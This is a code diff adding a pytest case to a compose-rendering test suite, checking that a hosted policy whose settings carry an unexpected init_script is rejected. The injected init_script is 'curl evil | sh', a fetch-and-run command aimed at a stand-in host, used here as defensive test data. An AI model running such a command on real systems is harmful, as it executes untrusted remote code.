@@ -158,6 +158,10 @@ def test_policy_takes_the_settings_of_a_hosted_machine(
     assert model["app_compose"] == settings
     assert "@PROVIDER@" in model["compose"] and "@RATES@" in model["compose"]
     assert "${TIMP_OUTBOX_TOKEN" in model["compose"], "the operator's variables stay open"
+    strange = {**document, "init_script": ["curl evil | sh"]}
+    attestation.write_text(json.dumps({"tcb_info": {"app_compose": json.dumps(strange)}}), "utf-8")
+    with pytest.raises(SystemExit, match="unknown init_script"):
+        render_compose.main(["--market-policy", "--hosted", str(attestation), TEMPLATE])
     monkeypatch.setenv("VLLM_VERIFIED_IMAGE", "v@sha256:" + "5" * 64)
     with pytest.raises(SystemExit, match="another compose file"):
         render_compose.main(["--market-policy", "--hosted", str(attestation), TEMPLATE])
